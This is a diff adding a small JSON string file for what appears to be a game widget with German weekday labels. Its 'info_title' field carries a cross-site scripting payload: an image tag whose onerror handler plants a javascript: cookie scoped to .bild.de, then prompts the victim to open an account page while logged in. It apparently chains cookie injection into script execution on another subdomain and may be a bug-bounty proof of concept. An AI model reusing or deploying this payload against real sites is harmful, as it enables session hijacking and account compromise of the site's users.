@@ -1,0 +1,10 @@
+{
+ "info_title": "<img src=x onerror=\"document.cookie='pscsciframesrc='+encodeURIComponent('javascript:alert(document.domain),self.bild.de')+'; domain=.bild.de; path=/';alert('Step 1 done. The cookie pscsciframesrc is now set for .bild.de. Next, open https://meinkonto.bild.de/?tab=meine-daten while logged in.')\">",
+ "info_subtitle": "",
+ "info_free2play": "",
+ "info_free2play_text": "",
+ "playBt": "Play",
+ "title_challenge": "",
+ "weekdays": "Mo,Di,Mi,Do,Fr,Sa,So",
+ "weekdays_short": "Mo,Di,Mi,Do,Fr,Sa,So"
+}
